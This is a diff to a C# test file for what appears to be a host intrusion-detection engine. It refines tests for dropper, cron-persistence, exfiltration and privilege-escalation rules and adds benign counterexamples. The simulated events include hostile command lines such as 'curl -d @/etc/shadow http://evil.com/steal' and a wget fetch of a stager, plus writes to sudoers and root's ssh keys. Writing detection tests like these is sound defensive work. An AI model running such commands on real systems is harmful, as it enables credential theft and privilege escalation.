@@ -43,9 +43,10 @@ internal static class PartM
         // M1: dropper from /tmp spawning a shell — should fire tmp-dropper
         var processEvent = new ProcessEvent(2001, 1, "init", "xmrig", "/tmp/xmrig", "/tmp", 1000, "/tmp/xmrig --donate", m0);
         var processAlerts = engine.Process(processEvent, m0);
-        // The lone process event may legitimately fire non-root-only (uid=1000 from
-        // /tmp); the assertion is that the tmp-dropper rule — which needs a Net
-        // event to satisfy its condition — does not fire on the process event alone.
+        // The lone process event may legitimately fire other rules (e.g.
+        // non-root-only); the assertion is that the tmp-dropper rule — which
+        // needs a Net event to satisfy its condition — does not fire on the
+        // process event alone.
         ctx.Check("malware M1: dropper process event does not fire alone", processAlerts.All(a => a.RuleName != "tmp-dropper"));
 
         var netEvent = new NetEvent(2001, "10.0.0.5:41000", "203.0.113.9", 7777, "SYN-SENT", m0.AddSeconds(1));
@@ -57,12 +58,18 @@ internal static class PartM
         ctx.Check("malware M1: tmp-dropper has Kill severity", netAlerts.Any(a => a.RuleName == "tmp-dropper" && a.Severity == Severity.Kill));
 
 
-        // M2: cron persistence — bash spawned by cron should fire cron-child
-
-        var m2Event = new ProcessEvent(2002, 44, "cron", "bash", "/bin/bash", "/tmp/malware.sh", 1000, "bash -c 'malware'", m0);
+        // M2: cron persistence — a shell spawned by cron executing a payload
+        // from /tmp is a true persistence attempt and should fire cron-child.
+        var m2Event = new ProcessEvent(2002, 44, "cron", "bash", "/tmp/malware.sh", "/tmp", 1000, "bash /tmp/malware.sh", m0);
         var m2Alerts = engine.Process(m2Event, m0);
-        ctx.Check("malware M2: bash spawned by cron fires cron-child", m2Alerts.Any(a => a.RuleName == "cron-child"));
+        ctx.Check("malware M2: cron-spawned shell from /tmp fires cron-child", m2Alerts.Any(a => a.RuleName == "cron-child"));
         ctx.Check("malware M2: cron-child has Kill severity", m2Alerts.Any(a => a.RuleName == "cron-child" && a.Severity == Severity.Kill));
+
+        // M2b: benign cron activity — a cron job running a system binary from
+        // /usr/bin is legitimate and must NOT fire cron-child.
+        var m2bEvent = new ProcessEvent(2020, 44, "cron", "bash", "/usr/bin/bash", "/var/spool/cron", 0, "bash /usr/local/bin/backup.sh", m0);
+        var m2bAlerts = engine.Process(m2bEvent, m0);
+        ctx.Check("malware M2b: benign cron job from /usr/bin does not fire cron-child", m2bAlerts.All(a => a.RuleName != "cron-child"));
 
         // M3: beaconing to C2 port — three connections within window should fire beacon
 
@@ -79,17 +86,18 @@ internal static class PartM
         ctx.Check("malware M3: third beacon hit fires beacon rule", conn3Alerts.Count >= 1 && conn3Alerts[0].RuleName == "beacon");
 
         ctx.Check("malware M3: beacon has NetBlock severity", conn3Alerts.Count > 0 ? conn3Alerts[0].Severity == Severity.NetBlock : false);
-        // M4: credential theft — curl/wget to suspicious endpoints
+        // M4: credential theft — curl uploading sensitive local data to a remote
+        // endpoint. A plain POST with no sensitive data reference must NOT fire
+        // (nothing suspicious about a POST request by itself).
 
+        var curlExfil = new ProcessEvent(2004, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -d @/etc/shadow http://evil.com/steal", m0);
+        var curlExfilAlerts = engine.Process(curlExfil, m0);
+        ctx.Check("malware M4: curl uploading /etc/shadow fires fetcher-exfil", curlExfilAlerts.Any(a => a.RuleName == "fetcher-exfil"));
+        ctx.Check("malware M4: fetcher-exfil has Kill severity", curlExfilAlerts.Any(a => a.RuleName == "fetcher-exfil" && a.Severity == Severity.Kill));
 
-        var curlEvent = new ProcessEvent(2004, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -X POST http://evil.com/creds", m0);
-        var curlAlerts = engine.Process(curlEvent, m0);
-        ctx.Check("malware M4: curl to suspicious endpoint fires fetcher-exfil", curlAlerts.Any(a => a.RuleName == "fetcher-exfil"));
-        ctx.Check("malware M4: fetcher-exfil has Kill severity", curlAlerts.Any(a => a.RuleName == "fetcher-exfil" && a.Severity == Severity.Kill));
-
-        var wgetEvent = new ProcessEvent(2005, 1, "init", "wget", "/usr/bin/wget", "/tmp", 1000, "wget -d http://evil.com/stager", m0.AddSeconds(1));
-        var wgetAlerts = engine.Process(wgetEvent, m0.AddSeconds(1));
-        ctx.Check("malware M4: wget to suspicious endpoint fires fetcher-exfil", wgetAlerts.Any(a => a.RuleName == "fetcher-exfil"));
+        var curlBenign = new ProcessEvent(2021, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -X POST http://api.example.com/submit -d '{\"job\":\"ok\"}'", m0.AddSeconds(1));
+        var curlBenignAlerts = engine.Process(curlBenign, m0.AddSeconds(1));
+        ctx.Check("malware M4b: plain POST with no sensitive data does not fire fetcher-exfil", curlBenignAlerts.All(a => a.RuleName != "fetcher-exfil"));
 
         // M5: reverse shell pattern — bash spawned from /tmp with suspicious command
 
@@ -106,11 +114,16 @@ internal static class PartM
         ctx.Check("malware M5: reverse shell + net fires tmp-dropper", revshellNetAlerts.Any(a => a.RuleName == "tmp-dropper"));
 
 
-        // M6: privilege escalation — process running as non-root (uid=1000)
+        // M6: privilege escalation — a non-root process writing a
+        // privilege-escalation path (sudoers). The file event confirms the
+        // write; the non-root process event confirms it was not root.
+        var privEscFile = new FileEvent("/etc/sudoers", "MODIFY", 2007, 1000);
+        var privEscFileAlerts = engine.Process(privEscFile, m0);
+        ctx.Check("malware M6: sudoers write alone does not fire (needs the process half)", privEscFileAlerts.All(a => a.RuleName != "non-root-only"));
 
-        var privEscEvent = new ProcessEvent(2007, 1, "init", "python3", "/tmp/exploit.py", "/tmp", 1000, "python3 exploit.py", m0);
-        var privEscAlerts = engine.Process(privEscEvent, m0);
-        ctx.Check("malware M6: non-root process fires non-root-only rule", privEscAlerts.Any(a => a.RuleName == "non-root-only"));
+        var privEscEvent = new ProcessEvent(2007, 1, "init", "python3", "/tmp/exploit.py", "/tmp", 1000, "python3 exploit.py", m0.AddSeconds(1));
+        var privEscAlerts = engine.Process(privEscEvent, m0.AddSeconds(1));
+        ctx.Check("malware M6: non-root process + sudoers write fires non-root-only", privEscAlerts.Any(a => a.RuleName == "non-root-only"));
         ctx.Check("malware M6: non-root-only has Kill severity", privEscAlerts.Any(a => a.RuleName == "non-root-only" && a.Severity == Severity.Kill));
 
 
@@ -193,18 +206,24 @@ internal static class PartM
         ctx.Check("malware M15: curl from /tmp fires shell-spawn", curlAlerts2.Any(a => a.RuleName == "shell-spawn"));
 
 
-        // M16: privilege escalation — process from /tmp as uid=1000 should fire non-root-only
+        // M16: privilege escalation — a non-root process writing root's ssh
+        // keys. The file event confirms the write; the non-root process event
+        // confirms it was not root.
+        var privEscFile2 = new FileEvent("/root/.ssh/authorized_keys", "CREATE", 2017, 1000);
+        var privEscFile2Alerts = engine.Process(privEscFile2, m0);
+        ctx.Check("malware M16: root ssh-key write alone does not fire (needs the process half)", privEscFile2Alerts.All(a => a.RuleName != "non-root-only"));
 
-        var privEscEvent2 = new ProcessEvent(2017, 1, "init", "python3", "/tmp/exploit.py", "/tmp/exploit.py", 1000, "python3 exploit.py", m0);
-        var privEscAlerts2 = engine.Process(privEscEvent2, m0);
-        ctx.Check("malware M16: non-root process from /tmp fires non-root-only", privEscAlerts2.Any(a => a.RuleName == "non-root-only"));
+        var privEscEvent2 = new ProcessEvent(2017, 1, "init", "python3", "/tmp/exploit.py", "/tmp/exploit.py", 1000, "python3 exploit.py", m0.AddSeconds(1));
+        var privEscAlerts2 = engine.Process(privEscEvent2, m0.AddSeconds(1));
+        ctx.Check("malware M16: non-root process + root ssh-key write fires non-root-only", privEscAlerts2.Any(a => a.RuleName == "non-root-only"));
 
 
-        // M17: cron persistence — bash spawned by cron should fire cron-child
+        // M17: cron persistence — a shell spawned by cron executing a payload
+        // from /home is a true persistence attempt and should fire cron-child.
 
-        var cronBashEvent = new ProcessEvent(2018, 44, "cron", "bash", "/bin/bash", "/tmp/malware.sh", 1000, "bash -c 'malware'", m0);
+        var cronBashEvent = new ProcessEvent(2018, 44, "cron", "bash", "/home/u/.local/bin/persist.sh", "/home/u", 1000, "bash /home/u/.local/bin/persist.sh", m0);
         var cronBashAlerts = engine.Process(cronBashEvent, m0);
-        ctx.Check("malware M17: bash spawned by cron fires cron-child", cronBashAlerts.Any(a => a.RuleName == "cron-child"));
+        ctx.Check("malware M17: cron-spawned shell from /home fires cron-child", cronBashAlerts.Any(a => a.RuleName == "cron-child"));
 
 
         // M18: dropper — process from /tmp with network to C2 port 4444 should fire tmp-dropper
